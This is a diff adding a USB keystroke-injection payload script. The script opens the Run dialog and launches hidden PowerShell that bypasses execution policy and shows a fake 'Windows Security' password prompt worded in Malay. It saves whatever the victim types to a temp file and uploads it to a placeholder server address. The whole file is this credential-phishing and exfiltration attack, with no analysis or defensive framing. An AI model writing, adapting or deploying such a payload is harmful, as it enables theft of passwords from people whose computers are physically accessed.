@@ -1,0 +1,17 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;$f=New-Object Windows.Forms.Form;$f.Text='Windows
+STRING  Security';$f.Size='380,200';$f.StartPosition='CenterScreen';$f.TopMost=$true;$l=New-Object
+STRING  Windows.Forms.Label;$l.Text='Masukkan kata laluan untuk
+STRING  teruskan';$l.SetBounds(20,10,330,25);$f.Controls.Add($l);$p=New-Object
+STRING  Windows.Forms.TextBox;$p.UseSystemPasswordChar=$true;$p.SetBounds(20,45,320,30);$f.Controls.Ad
+STRING d($p);$b=New-Object
+STRING  Windows.Forms.Button;$b.Text='OK';$b.SetBounds(255,90,85,28);$f.Controls.Add($b);$b.Add_Click(
+STRING {$s=$env:TEMP+'\p.txt';$p.Text|Out-File
+STRING  $s -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$s)|Out-Null;$f.Close()});$f.Accept
+STRING Button=$b;[void]$f.ShowDialog()"
+ENTER
